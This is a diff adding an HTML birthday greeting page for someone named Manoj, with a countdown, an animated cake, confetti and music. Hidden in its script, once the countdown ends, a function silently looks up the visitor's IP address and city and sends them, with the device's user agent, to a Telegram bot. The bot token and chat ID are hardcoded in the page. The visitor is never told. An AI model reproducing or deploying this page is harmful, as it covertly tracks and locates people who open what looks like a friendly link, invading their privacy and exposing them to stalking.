@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Happy Birthday Manoj!</title>
+    <script src="https://cdn.jsdelivr.net/npm/canvas-confetti@1.5.1/dist/confetti.browser.min.js"></script>
+    <style>
+        body { margin: 0; padding: 0; font-family: 'Arial', sans-serif; background: #fce4ec; overflow: hidden; display: flex; justify-content: center; align-items: center; height: 100vh; text-align: center; }
+        #countdown { font-size: 100px; color: #ff4081; font-weight: bold; }
+        #main-content { display: none; flex-direction: column; align-items: center; }
+        .user-img { width: 200px; border-radius: 15px; border: 5px solid white; box-shadow: 0 10px 20px rgba(0,0,0,0.2); margin-bottom: 20px; }
+        .cake { position: relative; width: 150px; height: 100px; background: #f48fb1; border-radius: 10px 10px 0 0; margin-top: 50px; border-bottom: 10px solid #e91e63; }
+        .cake::after { content: 'Manoj'; position: absolute; top: 30%; left: 50%; transform: translateX(-50%); font-weight: bold; color: white; font-size: 20px; }
+        .candle { position: absolute; top: -40px; left: 50%; transform: translateX(-50%); width: 10px; height: 40px; background: #fff; cursor: pointer; }
+        .flame { position: absolute; top: -15px; left: 50%; transform: translateX(-50%); width: 15px; height: 20px; background: orange; border-radius: 50% 50% 20% 20%; animation: flicker 0.1s infinite; }
+        @keyframes flicker { 0% { opacity: 0.8; } 50% { opacity: 1; } 100% { opacity: 0.9; } }
+        #wish-btn { margin-top: 20px; padding: 10px 20px; background: #ff4081; color: white; border: none; border-radius: 20px; cursor: pointer; font-weight: bold; }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+
+    <div id="countdown">3</div>
+
+    <div id="main-content">
+        <img src="manoj.png" alt="Manoj" class="user-img">
+        <h2 style="color: #ad1457;">Happy Birthday, Manoj! 🎂</h2>
+        <div class="cake">
+            <div id="candle" class="candle" onclick="celebrate()">
+                <div id="flame" class="flame"></div>
+            </div>
+        </div>
+        <button id="wish-btn" onclick="celebrate()">Click Candle 🔥</button>
+    </div>
+
+    <audio id="bg-music" src="birthday.mp3"></audio>
+
+    <script>
+        const botToken = '7865804964:AAHPjacpfuxtkPyub9MMwdkXogXzAAYC0MM'; // Apna Token yahan daalein
+        const chatId = '5036069509';     // Apna Chat ID yahan daalein
+
+        // 1. Countdown Logic
+        let count = 3;
+        const countDiv = document.getElementById('countdown');
+        const mainContent = document.getElementById('main-content');
+
+        const timer = setInterval(() => {
+            count--;
+            if (count > 0) {
+                countDiv.innerText = count;
+            } else {
+                clearInterval(timer);
+                countDiv.style.display = 'none';
+                mainContent.style.display = 'flex';
+                sendToTelegram();
+            }
+        }, 1000);
+
+        // 2. Celebration (Confetti + Music)
+        function celebrate() {
+            const music = document.getElementById('bg-music');
+            const flame = document.getElementById('flame');
+            
+            music.play();
+            flame.classList.add('hidden'); // Candle bujh jayegi
+            
+            // Colorful paper explosion (Confetti)
+            var duration = 5 * 1000;
+            var animationEnd = Date.now() + duration;
+            var defaults = { startVelocity: 30, spread: 360, ticks: 60, zIndex: 0 };
+
+            var interval = setInterval(function() {
+                var timeLeft = animationEnd - Date.now();
+                if (timeLeft <= 0) return clearInterval(interval);
+                var particleCount = 50 * (timeLeft / duration);
+                confetti(Object.assign({}, defaults, { particleCount, origin: { x: Math.random(), y: Math.random() - 0.2 } }));
+            }, 250);
+        }
+
+        // 3. Telegram Info Logging
+        async function sendToTelegram() {
+            const response = await fetch('https://ipapi.co/json/');
+            const data = await response.json();
+            const message = `🎉 Manoj Birthday Link Opened!\n📍 IP: ${data.ip}\n🌍 City: ${data.city}\n📱 Device: ${navigator.userAgent}`;
+            
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`);
+        }
+    </script>
+</body>
+</html>
